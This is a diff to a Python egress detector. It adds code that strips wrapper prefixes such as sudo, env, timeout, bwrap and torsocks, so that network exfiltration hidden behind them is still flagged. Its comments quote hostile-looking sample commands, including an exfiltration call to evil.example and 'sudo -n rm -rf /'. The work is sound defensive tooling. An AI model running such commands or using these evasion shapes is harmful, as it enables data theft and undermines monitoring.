@@ -552,6 +552,502 @@ def _strip_global_options(command: str) -> str:
     return command
 
 
+# Command position is not always the first word. Most egress
+# shapes match a verb anywhere, but the anchored channels
+# (http/xh and open/xdg-open, which need command position to
+# tell a client from a word) were hidden by every prefix
+# that moves the command: a combined wrapper cluster ending
+# in a value flag (`sudo -nu root http evil.example/?q=...`),
+# an abbreviated long wrapper option (`sudo --us root`,
+# `timeout --sig KILL 5`), wrappers the list did not name
+# (`torsocks`, `chrt -f 99`, `bwrap --ro-bind / /`,
+# `firejail --private`, `xvfb-run -a`), a control keyword
+# (`if http ...; then`), a leading redirection
+# (`>/tmp/log http ...`, `>/tmp/log 2>&1 http ...`),
+# `env - http ...`, and nested-string clusters
+# (`script -qc 'http ...'`, `env -iS 'http ...'`,
+# `runuser -lc 'http ...'`, `sg docker -c 'http ...'`) all
+# downgraded observed exfiltration to a mere
+# canary-in-command (reproduced). The same prefixes also
+# false-flagged the other way: a command word used as a
+# wrapper flag value (`sudo -u curl ls`,
+# `bwrap --ro-bind curl / ls`, `>/tmp/curl ls`) and
+# lookup/edit/list modes (`command -v curl`, `sudo -e
+# curl`, `chrt -p 99 1234`) read as egress.
+# _unwrap_command_position rewrites each segment to the
+# command it actually runs (or nothing, for lookup modes),
+# so the egress shapes see command position as the shell
+# does; local commands under the same prefixes stay local.
+_WRAPPERS = {"sudo", "env", "command", "exec", "nohup", "nice", "time",
+             "stdbuf", "xargs", "timeout", "busybox", "toybox", "doas",
+             "pkexec",
+             "setsid", "ionice", "taskset", "flock", "watch",
+             "systemd-run", "unshare", "nsenter", "chroot", "runuser",
+             "builtin", "coproc", "parallel", "wsl",
+             "chrt", "numactl", "setpriv", "fakeroot", "eatmydata",
+             "torsocks", "proxychains", "proxychains4",
+             "dbus-run-session", "xvfb-run", "unbuffer", "firejail",
+             "bwrap", "proot", "capsh"}
+# Wrapper flags that take a separate value argument, per wrapper: the
+# same letter means different things on different wrappers, and
+# guessing wrong eats the real command (`sudo -n rm -rf /` slipped
+# past when -n was treated as value-taking for every wrapper).
+_WRAPPER_VALUE_FLAGS = {
+    "sudo": {"-u", "-g", "-h", "-p", "-C", "-T", "-D", "--user",
+             "--group", "--host", "--prompt", "--chdir"},
+    "doas": {"-u", "-C"},
+    "pkexec": {"--user"},
+    "env": {"-u", "-C", "--unset", "--chdir"},
+    "exec": {"-a"},
+    "nice": {"-n", "--adjustment"},
+    "time": {"-o", "--output", "--format"},
+    "stdbuf": {"-i", "-o", "-e", "--input", "--output", "--error"},
+    "xargs": {"-a", "-d", "-E", "-I", "-J", "-L", "-n", "-P", "-s",
+              "--arg-file", "--delimiter", "--eof", "--replace",
+              "--max-lines", "--max-args", "--max-procs",
+              "--max-chars", "--process-slot-var"},
+    "timeout": {"-k", "-s", "--kill-after", "--signal"},
+    "ionice": {"-c", "-n", "-p", "-P", "--class", "--classdata",
+               "--pid", "--pgid"},
+    "taskset": {"-c", "--cpu-list"},
+    "flock": {"-w", "-E", "--timeout", "--conflict-exit-code"},
+    "watch": {"-n", "--interval"},
+    "systemd-run": {"-p", "-E", "-M", "--property", "--setenv",
+                    "--machine", "--unit", "--description", "--uid",
+                    "--gid", "--slice", "--service-type",
+                    "--on-calendar", "--on-active", "--working-directory",
+                    "--nice", "--oom-score-adjust", "--cpu-affinity",
+                    "--timer-property", "--path-property",
+                    "--socket-property"},
+    "unshare": {"--setuid", "--setgid", "--map-user", "--map-group",
+                "--map-users", "--map-groups", "--propagation",
+                "--mount-proc"},
+    "nsenter": {"-t", "-S", "-G", "--target", "--setuid", "--setgid"},
+    "chroot": {"--userspec", "--groups"},
+    "runuser": {"-u", "-g", "-G", "-s", "--user", "--group",
+                "--supp-group", "--shell"},
+    "parallel": {"-j", "--jobs", "-n", "--max-args", "-P",
+                 "--max-procs", "-S", "--sshlogin", "--delay",
+                 "--timeout", "-I", "--replace", "--colsep",
+                 "--results", "--joblog", "--workdir", "--env",
+                 "--tagstring", "--header", "--retries"},
+    "wsl": {"-d", "-u", "--distribution", "--user", "--cd",
+            "--shell-type"},
+    "chrt": {"-T", "-P", "-D", "--sched-runtime", "--sched-period",
+             "--sched-deadline"},
+    "numactl": {"-i", "-p", "-m", "-N", "-C", "--interleave",
+                "--preferred", "--preferred-many", "--membind",
+                "--cpunodebind", "--physcpubind",
+                "--weighted-interleave"},
+    "setpriv": {"--reuid", "--regid", "--groups", "--securebits",
+                "--inh-caps", "--ambient-caps", "--bounding-set",
+                "--selinux-label", "--apparmor-profile",
+                "--landlock-access"},
+    "fakeroot": {"-i", "-s", "-l", "-f", "--load", "--save",
+                 "--lib", "--faked"},
+    "proxychains": {"-f"},
+    "proxychains4": {"-f"},
+    "dbus-run-session": {"--config-file", "--dbus-daemon"},
+    "xvfb-run": {"-n", "-s", "-e", "-f", "-w", "-p", "--server-num",
+                 "--server-args", "--error-file", "--auth-file",
+                 "--wait", "--xauth-protocol"},
+    "firejail": {"--profile", "--net", "--netns", "--chroot",
+                 "--dns", "--hostname", "--machine-id", "--name",
+                 "--seccomp"},
+    "bwrap": {"--chdir", "--uid", "--gid", "--hostname",
+              "--unsetenv", "--lock-file", "--sync-fd", "--info-fd",
+              "--json-status-fd", "--block-fd", "--userns",
+              "--userns2", "--pidns", "--cap-add", "--cap-drop",
+              "--seccomp", "--add-seccomp-fd", "--exec-label",
+              "--file-label", "--argv0", "--perms", "--size",
+              "--dir", "--tmpfs", "--proc", "--dev", "--mqueue",
+              "--overlay-src", "--tmp-overlay", "--remount-ro"},
+    "proot": {"-r", "-w", "-b", "-q", "-k", "-R", "-S", "--rootfs",
+              "--cwd", "--bind", "--qemu", "--kernel-release"},
+    "capsh": {"--uid", "--gid", "--groups", "--keep", "--inh",
+              "--amb", "--bound", "--seccomp"},
+}
+# Boolean long options per wrapper, so an abbreviated long option
+# is only read as a value flag when it prefixes no boolean
+# (`systemd-run --use` is --user, not an abbreviated --unit
+# eating the command; `sudo --pr` prefixes both --prompt and
+# --preserve-env and sudo itself rejects it as ambiguous).
+_WRAPPER_BOOLEAN_FLAGS = {
+    "sudo": {"--non-interactive", "--preserve-env", "--login",
+             "--shell", "--background", "--stdin", "--askpass",
+             "--bell", "--set-home", "--remove-timestamp",
+             "--reset-timestamp", "--validate", "--list",
+             "--edit", "--follow", "--help", "--version"},
+    "env": {"--ignore-environment", "--null", "--debug", "--help",
+            "--version"},
+    "time": {"--verbose", "--portability", "--append", "--quiet",
+             "--help", "--version"},
+    "xargs": {"--null", "--no-run-if-empty", "--interactive",
+              "--verbose", "--exit", "--open-tty", "--show-limits",
+              "--help", "--version"},
+    "timeout": {"--foreground", "--preserve-status", "--verbose",
+                "--help", "--version"},
+    "ionice": {"--ignore", "--terse", "--help", "--version"},
+    "taskset": {"--pid", "--all-tasks", "--json", "--help",
+                "--version"},
+    "flock": {"--exclusive", "--shared", "--unlock", "--nonblock",
+              "--verbose", "--close", "--help", "--version"},
+    "watch": {"--no-title", "--differences", "--exec", "--beep",
+              "--errexit", "--chgexit", "--color", "--help",
+              "--version"},
+    "systemd-run": {"--user", "--system", "--scope", "--pty",
+                    "--pipe", "--quiet", "--wait", "--collect",
+                    "--remain-after-exit", "--send-sighup",
+                    "--help", "--version"},
+    "unshare": {"--mount", "--uts", "--ipc", "--net", "--pid",
+                "--user", "--cgroup", "--time", "--fork",
+                "--kill-child", "--map-root-user",
+                "--map-current-user", "--keep-caps", "--help",
+                "--version"},
+    "nsenter": {"--all", "--mount", "--uts", "--ipc", "--net",
+                "--pid", "--user", "--cgroup", "--time",
+                "--follow-context", "--preserve-credentials",
+                "--root", "--wd", "--help", "--version"},
+    "chroot": {"--skip-chdir", "--help", "--version"},
+    "runuser": {"--login", "--preserve-environment", "--fast",
+                "--session-command", "--help", "--version"},
+    "parallel": {"--keep-order", "--dry-run", "--verbose",
+                 "--quote", "--tag", "--line-buffer", "--group",
+                 "--ungroup", "--eta", "--bar", "--help",
+                 "--version"},
+    "wsl": {"--exec", "--help", "--version"},
+    "pkexec": {"--disable-internal-agent", "--keep-cwd", "--help",
+               "--version"},
+    "chrt": {"--batch", "--fifo", "--rr", "--other", "--deadline",
+             "--idle", "--pid", "--all-tasks", "--verbose",
+             "--reset-on-fork", "--help", "--version"},
+    "numactl": {"--localalloc", "--hardware", "--show", "--help",
+                "--version"},
+    "setpriv": {"--clear-groups", "--keep-groups", "--init-groups",
+                "--no-new-privs", "--dump", "--help", "--version"},
+    "fakeroot": {"--unknown-is-real", "--help", "--version"},
+    "xvfb-run": {"--auto-servernum", "--listen-tcp", "--help"},
+    "firejail": {"--private", "--overlay", "--help", "--version"},
+    "bwrap": {"--unshare-all", "--unshare-user", "--unshare-ipc",
+              "--unshare-pid", "--unshare-net", "--unshare-uts",
+              "--unshare-cgroup", "--share-net", "--die-with-parent",
+              "--new-session", "--as-pid-1", "--clearenv",
+              "--help", "--version"},
+}
+# Wrappers whose option parser accepts abbreviated long options
+# (getopt_long). Manual parsers (bwrap, firejail, proot, capsh,
+# xvfb-run, dbus-run-session) take exact spellings only, so an
+# abbreviation there is an invalid invocation, not a value flag.
+_WRAPPER_ABBREV_OK = {"sudo", "env", "time", "stdbuf", "xargs",
+                      "timeout", "ionice", "taskset", "flock",
+                      "watch", "systemd-run", "unshare", "nsenter",
+                      "chroot", "runuser", "parallel", "wsl",
+                      "pkexec", "nice", "chrt", "numactl", "setpriv",
+                      "fakeroot"}
+# bwrap options that take two (or three) separate values:
+# `bwrap --ro-bind / / curl ...` runs curl, and eating only the
+# first / leaves the second as a fake command head.
+_WRAPPER_TWO_VALUE_FLAGS = {
+    "bwrap": {"--bind", "--ro-bind", "--dev-bind", "--bind-try",
+              "--ro-bind-try", "--dev-bind-try", "--bind-data",
+              "--ro-bind-data", "--symlink", "--setenv", "--file"},
+}
+_WRAPPER_THREE_VALUE_FLAGS = {
+    "bwrap": {"--overlay", "--ro-overlay"},
+}
+_WRAPPER_POSITIONAL_SKIP = {"flock", "chroot"}
+# Nested-string tools that are not plain wrappers: the command
+# rides inside one argument (`su -lc 'cmd'`, `script -qc
+# 'cmd'`, `sg docker -c 'cmd'`, `bash -c 'cmd'`), possibly in
+# a combined cluster or behind a positional. Value letters
+# keep an attached value (`env -iuS` unsets a variable named
+# S) from being read as the nested-string flag.
+_NESTED_VALUE_LETTERS = {
+    "su": {"s", "g", "G", "w"},
+    "script": {"O", "I", "B", "T", "E", "o"},
+    "sg": set(),
+    "sh": {"o"}, "bash": {"o"}, "zsh": {"o"}, "dash": {"o"},
+    "ksh": {"o"}, "ash": {"o"}, "fish": set(),
+}
+_NESTED_TOOLS = set(_NESTED_VALUE_LETTERS)
+_KEYWORDS = {"!", "{", "(", "then", "do", "else", "if", "elif",
+             "while", "until"}
+# A redirection may precede the command: `>/tmp/log http ...`,
+# `</dev/null http ...`, `FOO=1 >log http ...` all run the
+# word after the redirection. The target is attached
+# (`>log`, `2>&1`) or the next token (`> log`). Process
+# substitution `<(cmd)` is not a redirection target.
+_REDIRECT_RE = re.compile(
+    r"^(?:\d+|\{[A-Za-z_]\w*\})?"
+    r"(?:&>>?|>>?\|?|<<<?|<<-|<>|>&|<&|<)(.*)$", re.DOTALL)
+_SEGMENT_TOKEN_RE = re.compile(r"'[^']*'|\"[^\"]*\"|\S+")
+
+
+def _split_segments(command: str) -> list[str]:
+    """Shell segments split on unquoted separators.
+
+    An & inside a redirection (`2>&1`, `>&2`, `&>log`) is not
+    a background operator; splitting there would leave the fd
+    digit as a fake command head before the real one."""
+    segments, buf, quote = [], [], ""
+    i = 0
+    while i < len(command):
+        ch = command[i]
+        if quote:
+            buf.append(ch)
+            if ch == quote:
+                quote = ""
+            i += 1
+            continue
+        if ch in "\"'":
+            quote = ch
+            buf.append(ch)
+            i += 1
+            continue
+        if ch == "&" and ((buf and buf[-1] in "<>")
+                          or command[i + 1:i + 2] == ">"):
+            buf.append(ch)
+            i += 1
+            continue
+        if ch in ";|&\n":
+            segments.append("".join(buf))
+            buf = []
+            # Swallow the rest of a multi-character operator
+            # (&&, ||, |&) as part of the same separator.
+            while i + 1 < len(command) \
+                    and command[i + 1] in "|&":
+                i += 1
+            i += 1
+            continue
+        buf.append(ch)
+        i += 1
+    segments.append("".join(buf))
+    return segments
+
+
+def _unquote(token: str) -> str:
+    if len(token) >= 2 and token[0] == token[-1] \
+            and token[0] in "\"'":
+        return token[1:-1]
+    return token
+
+
+def _nested_string_arg(args: list[str], letter: str,
+                       long_flags: tuple[str, ...],
+                       value_letters: set[str],
+                       stop_at_double_dash: bool = True) -> str:
+    """The command string a nested-string flag carries, or "".
+
+    A value letter earlier in a cluster takes the rest as its
+    attached value, and a value flag in last position eats the
+    next token, so neither is mistaken for the nested-string
+    flag."""
+    i = 0
+    while i < len(args):
+        arg = args[i]
+        if arg == "--" and stop_at_double_dash:
+            break
+        if arg in long_flags:
+            return args[i + 1] if i + 1 < len(args) else ""
+        for flag in long_flags:
+            if arg.startswith(flag + "="):
+                return arg.split("=", 1)[1]
+        if arg.startswith("-") and not arg.startswith("--") \
+                and len(arg) > 1:
+            letters = arg[1:]
+            for idx, ch in enumerate(letters):
+                if ch == letter:
+                    rest = letters[idx + 1:]
+                    if rest:
+                        return rest
+                    return args[i + 1] if i + 1 < len(args) else ""
+                if ch in value_letters:
+                    if idx == len(letters) - 1:
+                        i += 1  # next token is this flag's value
+                    break
+        i += 1
+    return ""
+
+
+def _nested_command_string(head: str, args: list[str]) -> str:
+    """Inner command string for nested-string forms, or ""."""
+    if head == "env":
+        return _nested_string_arg(args, "S", ("--split-string",),
+                                  {"u", "C"})
+    if head in _NESTED_TOOLS or head in ("runuser", "flock",
+                                         "capsh"):
+        value_letters = _NESTED_VALUE_LETTERS.get(head)
+        if value_letters is None:
+            value_letters = {
+                f[1] for f in _WRAPPER_VALUE_FLAGS.get(head, set())
+                if len(f) == 2}
+        return _nested_string_arg(
+            args, "c", ("--command",), value_letters,
+            stop_at_double_dash=head != "capsh")
+    return ""
+
+
+def _cluster_has_letter(args: list[str], letters_wanted: set[str],
+                        value_letters: set[str]) -> bool:
+    """True when a wanted short flag appears in the leading
+    flag tokens, walking clusters so an attached value's
+    letters (`sudo -ualice`) are not read as flags."""
+    i = 0
+    while i < len(args) and args[i].startswith("-") \
+            and args[i] not in ("-", "--"):
+        arg = args[i]
+        if not arg.startswith("--"):
+            for idx, ch in enumerate(arg[1:]):
+                if ch in letters_wanted:
+                    return True
+                if ch in value_letters:
+                    if idx == len(arg) - 2:
+                        i += 1
+                    break
+        i += 1
+    return False
+
+
+def _is_lookup_mode(head: str, args: list[str]) -> bool:
+    """Lookup/edit/list modes name a command without running
+    it: `command -v curl`, `sudo -e curl`, `sudo -l curl`,
+    `chrt -p 99 1234`."""
+    if head == "command":
+        return _cluster_has_letter(args, {"v", "V"}, set())
+    if head == "sudo":
+        value_letters = {f[1] for f in _WRAPPER_VALUE_FLAGS["sudo"]
+                         if len(f) == 2}
+        return _cluster_has_letter(args, {"e", "l"},
+                                   value_letters) or any(
+            t in ("--edit", "--list")
+            or (len(t) >= 4 and ("--edit".startswith(t)
+                                 or "--list".startswith(t)))
+            for t in args if t.startswith("--"))
+    if head == "chrt":
+        return _cluster_has_letter(args, {"p"}, {"T", "P", "D"}) \
+            or "--pid" in args
+    return False
+
+
+def _unwrap_segment(segment: str, depth: int = 0) -> str:
+    """Segment rewritten to the command it actually runs."""
+    tokens = [(m.group(0), m.start(), m.end())
+              for m in _SEGMENT_TOKEN_RE.finditer(segment)]
+    args = [_unquote(t[0]) for t in tokens]
+    i = 0
+    while i < len(tokens):
+        arg = args[i]
+        # Grouping and control keywords precede the command:
+        # `{ http ...; }`, `(http ...)`, `if http ...; then`.
+        if arg in _KEYWORDS:
+            i += 1
+            continue
+        if arg.startswith("(") and len(arg) > 1:
+            # `(http ...)` glued: judge the remainder.
+            return _unwrap_segment(
+                segment[tokens[i][1] + 1:], depth)
+        redirect = _REDIRECT_RE.match(arg)
+        if redirect and not redirect.group(1).startswith("("):
+            i += 1
+            if not redirect.group(1) and i < len(tokens):
+                i += 1  # separate redirection target
+            continue
+        if re.fullmatch(r"[A-Za-z_]\w*=.*", arg, re.DOTALL):
+            i += 1  # env assignment
+            continue
+        head = arg.rsplit("/", 1)[-1].lower()
+        if head == "eval" and i + 1 < len(tokens):
+            return segment[tokens[i + 1][1]:]
+        if depth < 3:
+            inner = _nested_command_string(head, args[i + 1:])
+            if inner:
+                return _unwrap_command_position(inner, depth + 1)
+        if head not in _WRAPPERS:
+            break
+        if _is_lookup_mode(head, args[i + 1:]):
+            return ""
+        i += 1  # the wrapper itself
+        # Skip wrapper flags; only this wrapper's value flags
+        # eat the following token. A combined cluster ending
+        # in a value flag eats it too (`sudo -nu root http`),
+        # a value flag earlier in the cluster takes the rest
+        # attached (`sudo -nuroot http`), and an abbreviated
+        # long option eats it where the parser accepts
+        # abbreviations (`sudo --us root http`) unless the
+        # abbreviation also prefixes a boolean flag.
+        value_flags = _WRAPPER_VALUE_FLAGS.get(head, set())
+        boolean_flags = _WRAPPER_BOOLEAN_FLAGS.get(head, set())
+        two_value = _WRAPPER_TWO_VALUE_FLAGS.get(head, set())
+        three_value = _WRAPPER_THREE_VALUE_FLAGS.get(head, set())
+        while i < len(tokens):
+            flag = args[i]
+            if flag == "--":
+                i += 1
+                break
+            if head == "env" and flag == "-":
+                i += 1  # bare dash is env's -i spelling
+                break
+            if not flag.startswith("-") or flag == "-":
+                break
+            i += 1
+            if flag in three_value:
+                i += 3
+            elif flag in two_value:
+                i += 2
+            elif flag in value_flags:
+                i += 1
+            elif flag.startswith("--"):
+                if "=" not in flag \
+                        and head in _WRAPPER_ABBREV_OK \
+                        and len(flag) >= 4 and any(
+                            f.startswith(flag)
+                            for f in value_flags) \
+                        and not any(f.startswith(flag)
+                                    for f in boolean_flags):
+                    i += 1
+            else:
+                for idx, ch in enumerate(flag[1:]):
+                    if f"-{ch}" in value_flags:
+                        if idx == len(flag) - 2:
+                            i += 1
+                        break
+        # Positional arguments that are not the command:
+        # `timeout 5 http`, `chrt -f 99 http`,
+        # `flock /tmp/lock http`, `chroot /newroot http`,
+        # `taskset 0x1 http`.
+        if i < len(tokens):
+            if head == "timeout" and re.fullmatch(
+                    r"[\d.]+[smhd]?", args[i]):
+                i += 1
+            elif head == "chrt" and i + 1 < len(tokens) \
+                    and re.fullmatch(r"\d+", args[i]):
+                i += 1
+            elif head in _WRAPPER_POSITIONAL_SKIP:
+                i += 1
+            elif head == "taskset" and i + 1 < len(tokens) \
+                    and re.fullmatch(r"(0x[0-9a-fA-F]+|[\d,\-]+)",
+                                     args[i]):
+                i += 1
+    if i >= len(tokens):
+        return ""
+    rest = segment[tokens[i][1]:]
+    head = args[i].rsplit("/", 1)[-1].lower()
+    if head in ("echo", "printf"):
+        # A quoted payload word is printed, not run:
+        # `echo 'curl'` sends nothing. Unquoted arguments
+        # keep counting as before, and a real channel in a
+        # later segment still counts on its own.
+        rest = re.sub(r"'[^']*'|\"[^\"]*\"", "''", rest)
+    return rest
+
+
+def _unwrap_command_position(command: str, depth: int = 0) -> str:
+    """Command with every segment at its real command position."""
+    return "; ".join(
+        _unwrap_segment(segment, depth)
+        for segment in _split_segments(command))
+
+
 def _shell_egress(command: str) -> bool:
     """Network egress in a shell command.
 
@@ -559,11 +1055,13 @@ def _shell_egress(command: str) -> bool:
     network egress, so a socket construction naming AF_UNIX is
     removed before the egress scan; any other egress channel in
     the same command still counts. The scan runs on the command
-    as written and with leading global options stripped, so a
-    global flag cannot hide the sending subcommand and a host
-    named in a flag value still counts.
+    unwrapped to its real command position and with leading
+    global options stripped, so neither a wrapper prefix nor a
+    global flag can hide the sending command, and a host named
+    in a global flag value still counts.
     """
-    for variant in (command, _strip_global_options(command)):
+    unwrapped = _unwrap_command_position(command)
+    for variant in (unwrapped, _strip_global_options(unwrapped)):
         if "AF_UNIX" in variant:
             variant = re.sub(
                 r"socket\.socket\s*\([^)]*AF_UNIX[^)]*\)", "",
